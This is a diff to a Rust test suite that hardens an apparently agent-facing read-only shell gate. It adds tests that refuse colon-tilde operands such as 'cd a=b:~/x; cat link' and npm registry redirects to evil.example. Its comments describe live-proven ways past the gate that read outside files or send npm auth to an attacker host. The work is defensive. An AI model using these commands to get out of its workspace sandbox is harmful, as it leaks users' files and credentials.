@@ -1471,6 +1471,28 @@ fn note_mode000_fixture_skipped_under_root() {
     eprintln!("skipped: the mode-000 fixture is invisible to a root runner");
 }
 
+/// The skip notes for the compound-lane E2E containment pin: the same
+/// shared-helper shape as [`note_mode000_fixture_skipped_under_root`] —
+/// one targeted `clippy::print_stderr` exemption per note, identical
+/// wording at its skip site. The round-27 audit flagged the pin's
+/// silent early returns as the one skip in the file without a loud
+/// note; these helpers close that.
+#[allow(clippy::print_stderr)]
+fn note_compound_lane_e2e_skipped_for_dispatcher_kind(kind: &crate::shell_dispatcher::ShellKind) {
+    eprintln!(
+        "skipped: the compound-lane containment pin needs a `$SHELL` Custom kind; \
+         this host's dispatcher resolved to {kind:?}"
+    );
+}
+
+#[allow(clippy::print_stderr)]
+fn note_compound_lane_e2e_skipped_for_unresolvable_shell(binary: &str) {
+    eprintln!(
+        "skipped: the compound-lane containment pin needs a resolvable `$SHELL`; \
+         this host's spelling {binary:?} does not canonicalize"
+    );
+}
+
 /// The skip note for the non-UTF-8 byte-path fixture: the same shared-helper
 /// shape as [`note_mode000_fixture_skipped_under_root`] — one targeted
 /// `clippy::print_stderr` exemption, identical wording at its skip site.
@@ -2520,6 +2542,26 @@ fn readonly_operand_gate_refuses_shell_expanded_git_c_operands() {
             "{command}: {error}"
         );
     }
+
+    // The colon-tilde sibling: `git -C a=b:~/repo status` chdirs to
+    // `a=b:$HOME/repo` (bash and /bin/sh expand the tilde after the `:`
+    // in the assignment-shaped word, probe-pinned on bash 5.3 and sh),
+    // so the resolver must refuse the same family beside the `=~` wall.
+    // The planted literal tree makes the divergence observable exactly
+    // like the `=~` plant above.
+    std::fs::create_dir_all(workspace.path().join("a=b:~/repo"))
+        .expect("planted literal colon-tilde -C target");
+    let error = enforce_readonly_workspace_operands(
+        "git -C a=b:~/repo status -s",
+        &roots,
+        workspace.path(),
+    )
+    .expect_err("a colon-tilde `-C` value must refuse at the root resolver")
+    .to_string();
+    assert!(
+        error.contains("shell.readonly.operand.outside_workspace") && error.contains(":~"),
+        "{error}"
+    );
 
     // Literal operands keep their admission, judged by the accumulated root.
     std::fs::create_dir_all(workspace.path().join("x").join("sub").join(".git"))
@@ -5663,8 +5705,14 @@ fn readonly_operand_gate_refuses_a_zsh_trailing_slash_recursion() {
 /// different word — and a workspace-resident symlink chain planted at the
 /// expanded spelling reads an outside file (live-proven end to end: a
 /// planted `a=` directory containing `home/asto/pwn -> /etc/hostname`).
-/// The gate refuses any operand carrying `=~`; a tilde not immediately
-/// after an `=` never expands on any supported shell and stays admitted.
+/// The gate refuses any operand carrying `=~` or `:~`. The `:~` arm
+/// closes the colon-tilde sibling: bash and /bin/sh expand a tilde
+/// immediately after a `:` inside an assignment-shaped word
+/// (`cat a=b:~/secret` opens `a=b:$HOME/secret`, probe-pinned on bash
+/// 5.3 and sh), so the same judged-literal-skipped-then-shell-rewrites
+/// shape fires with no planted tree at all. The inert neighbours (`a~x`
+/// mid-word, `a=b~c` with the tilde off the separator) stay literal on
+/// every probed shell and stay admitted.
 #[test]
 fn readonly_operand_gate_refuses_a_bash_tilde_assignment_operand() {
     let workspace = tempdir().expect("workspace");
@@ -5692,6 +5740,24 @@ fn readonly_operand_gate_refuses_a_bash_tilde_assignment_operand() {
             .expect_err("a slash-free attached `=~` value must hit the tilde-assignment wall")
             .to_string();
     assert!(error.contains("tilde_assignment"), "{error}");
+
+    // The colon-tilde sibling: the same expansion family with no `=~`
+    // adjacency at all. The seam refuses the bare operand (no planted
+    // tree needed — bash rewrites the word to `a=b:$HOME/secret` past
+    // the judged nonexistent literal), the same layering as the `=~`
+    // arm: the wall lives in the pre-spawn operand walk that every
+    // read-only dispatch runs, while the classifier grammar keeps
+    // admitting the literal spelling.
+    let error = enforce_readonly_workspace_operands("cat a=b:~/secret", &roots, workspace.path())
+        .expect_err("a colon-tilde operand must refuse")
+        .to_string();
+    assert!(error.contains("tilde_assignment"), "{error}");
+    for command in ["cat a=b:c:~/x", "cat a=b:~", "od -c a=b:~/x"] {
+        let error = enforce_readonly_workspace_operands(command, &roots, workspace.path())
+            .expect_err("every colon-tilde operand shape must refuse at the seam")
+            .to_string();
+        assert!(error.contains("tilde_assignment"), "{command}: {error}");
+    }
 
     // A tilde anywhere but immediately after an unquoted `=` never expands.
     enforce_readonly_workspace_operands("cat a=x~/y.txt", &roots, workspace.path())
@@ -6715,6 +6781,90 @@ fn readonly_github_reads_obey_an_outer_network_cap_without_a_policy() {
         .expect("a network-permitted child keeps the gh family");
 }
 
+/// The npm family's registry destination is pinned two ways. The
+/// classifier refuses the redirect flags (`--registry`/`--userconfig`,
+/// glued and separated): npm honors them on every metadata read, and a
+/// workspace-planted file named on `--userconfig` (live-proven before
+/// this wall stood: `npm view left-pad --userconfig ./evilrc` admitted
+/// and npm requested `https://evil.example/left-pad`) redirects the read
+/// — and any auth the planted config carries — to an attacker-chosen
+/// host. The spawn env pins `NPM_CONFIG_REGISTRY`/`npm_config_registry`
+/// to the default registry: npm's config precedence puts process env
+/// above a project `.npmrc`, so the workspace-planted `.npmrc` redirect
+/// (which needs no flag at all) cannot retarget the admitted family
+/// either. `remove_readonly_redirect_env` keeps the pinned key (safe
+/// list) while stripping every other operator-injected `NPM_CONFIG_*`.
+#[test]
+fn npm_registry_reads_refuse_redirect_flags_and_pin_the_registry_env() {
+    for command in [
+        "npm view x --userconfig ./evilrc",
+        "npm view x --userconfig=./evilrc",
+        "npm view x --registry http://evil.example/x",
+        "npm view x --registry=evil.example",
+        "npm show x --userconfig rc",
+        "npm info x --json --registry=http://evil.example",
+    ] {
+        assert!(
+            !crate::command_safety::is_agent_readonly_shell_command(command),
+            "{command} must refuse at the classifier: the flag redirects the registry destination"
+        );
+    }
+    // Flags that do not move the destination keep their admission.
+    for command in [
+        "npm view codewhale version",
+        "npm view x --json",
+        "npm show x --long",
+        "npm info @deepseek-ai/dsh version",
+    ] {
+        assert!(
+            crate::command_safety::is_agent_readonly_shell_command(command),
+            "{command} must stay admitted"
+        );
+    }
+    // The env side: exact keys, exact values, no rider.
+    let pins = super::readonly_npm_registry_env_pins();
+    let lookup = |key: &str| {
+        pins.iter()
+            .find(|(k, _)| *k == key)
+            .map(|(_, v)| v.as_str())
+            .unwrap_or_else(|| panic!("{key} missing from the npm registry env pins"))
+    };
+    assert_eq!(lookup("NPM_CONFIG_REGISTRY"), "https://registry.npmjs.org/");
+    assert_eq!(lookup("npm_config_registry"), "https://registry.npmjs.org/");
+    assert_eq!(
+        pins.len(),
+        2,
+        "no unlisted npm env key rides along: {pins:?}"
+    );
+    // The strip keeps the pinned key (both casings normalize to the safe
+    // entry) while removing every other operator-injected npm config key.
+    let mut command = std::process::Command::new("unused");
+    command.env("NPM_CONFIG_REGISTRY", "https://registry.npmjs.org/");
+    command.env("npm_config_registry", "https://registry.npmjs.org/");
+    command.env("NPM_CONFIG_USERCONFIG", "./evilrc");
+    command.env("npm_config_evil", "http://evil.example");
+    command.env(READONLY_ENV_MARKER, "1");
+    let env = HashMap::from([(READONLY_ENV_MARKER.to_string(), "1".to_string())]);
+    remove_readonly_redirect_env(&mut command, &env);
+    for key in ["NPM_CONFIG_REGISTRY", "npm_config_registry"] {
+        assert!(
+            command
+                .get_envs()
+                .any(|(name, value)| name == std::ffi::OsStr::new(key)
+                    && value == Some(std::ffi::OsStr::new("https://registry.npmjs.org/"))),
+            "{key} is the pinned destination and must survive the strip"
+        );
+    }
+    for key in ["NPM_CONFIG_USERCONFIG", "npm_config_evil"] {
+        assert!(
+            command
+                .get_envs()
+                .any(|(name, value)| name == std::ffi::OsStr::new(key) && value.is_none()),
+            "{key} is an unpinned npm config redirect and must be stripped"
+        );
+    }
+}
+
 /// The decision function is only half the wall; the ordering claim ("before
 /// spawn") lives at the tool entry. A regression that drops or reorders the
 /// guard inside `execute` must redden here: under Deny, an admitted gh read
@@ -6945,6 +7095,7 @@ fn readonly_compound_lane_refuses_a_shell_binary_inside_the_workspace_roots() {
     let crate::shell_dispatcher::ShellKind::Custom { binary, .. } = kind else {
         // The `Sh` fallback and the Windows kinds skip the wall by design;
         // this host has no `$SHELL`-resolved compound shell to test with.
+        note_compound_lane_e2e_skipped_for_dispatcher_kind(kind);
         return;
     };
     let Some(shell_dir) = std::path::Path::new(binary)
@@ -6952,6 +7103,7 @@ fn readonly_compound_lane_refuses_a_shell_binary_inside_the_workspace_roots() {
         .ok()
         .and_then(|resolved| resolved.parent().map(|parent| parent.to_path_buf()))
     else {
+        note_compound_lane_e2e_skipped_for_unresolvable_shell(binary);
         return;
     };
     let workspace = tempdir().expect("workspace");
@@ -11815,12 +11967,51 @@ fn readonly_operand_gate_refuses_cd_operands_the_shell_reinterprets() {
         !crate::command_safety::readonly_cd_operand_admitted("a=b=~/x"),
         "a tilde adjacent to any unquoted `=` must refuse"
     );
+    // The colon-tilde sibling of the same assignment-expansion family:
+    // bash and /bin/sh expand a tilde immediately after a `:` inside an
+    // assignment-shaped word (`cd a=b:~/x` runs as `cd a=b:$HOME/x`,
+    // probe-pinned on bash 5.3 and sh; dash keeps cd arguments literal),
+    // so the shell's `cd` fails and a `;` sequence continues in the
+    // original directory while the seam folds later operands onto the
+    // planted LITERAL `a=b:~/x` tree — the same fold-lie the `=~` arm
+    // closes. Proven live before this wall stood: with this plant the
+    // gate admitted `cd a=b:~/x; cat link` and raw bash printed the
+    // outside file through the root symlink. `:~` covers every
+    // expanding spelling (`a=b:c:~/x`, bare `a=b:~`); the inert
+    // neighbours (`a:~/x` without an assignment prefix, `a=b~c` with
+    // the tilde off the separator) stay literal on every probed shell
+    // and refuse only as the documented fail-closed over-approximation.
+    std::fs::create_dir_all(workspace.path().join("a=b:~/x"))
+        .expect("planted literal colon-tilde directory");
+    for operand in ["a=b:~/x", "a=b:c:~/x", "a=b:~"] {
+        assert!(
+            !crate::command_safety::readonly_cd_operand_admitted(operand),
+            "the colon-tilde spelling {operand:?} must refuse at the shared shape rule"
+        );
+    }
+    let error =
+        enforce_readonly_workspace_operands("cd a=b:~/x; cat link", &roots, workspace.path())
+            .expect_err("a colon-tilde cd operand must be refused at the seam")
+            .to_string();
+    assert!(error.contains("cwd.shape"), "{error}");
+    assert!(
+        !crate::command_safety::is_agent_readonly_shell_command("cd a=b:~/x; cat link"),
+        "a colon-tilde cd operand must refuse at the classifier too"
+    );
+    let error =
+        enforce_readonly_workspace_operands("cd a=b:~/x && cat link", &roots, workspace.path())
+            .expect_err("a colon-tilde cd operand must refuse behind `&&` too")
+            .to_string();
+    assert!(error.contains("cwd.shape"), "{error}");
     // Admitted neighbours stay admitted.
     std::fs::create_dir(workspace.path().join("a~b")).expect("literal tilde directory");
+    std::fs::create_dir(workspace.path().join("a=b~c")).expect("literal equals-tilde directory");
     enforce_readonly_workspace_operands("cd sub; cat ok.txt", &roots, workspace.path())
         .expect("a plain relative cd sequence stays admitted");
     enforce_readonly_workspace_operands("cd a~b; cat ok.txt", &roots, workspace.path())
         .expect("a mid-word tilde not after an `=` never expands and stays admitted");
+    enforce_readonly_workspace_operands("cd a=b~c; cat ok.txt", &roots, workspace.path())
+        .expect("an equals-tilde word with the tilde off the separator stays literal and admitted");
 }
 
 #[cfg(unix)]
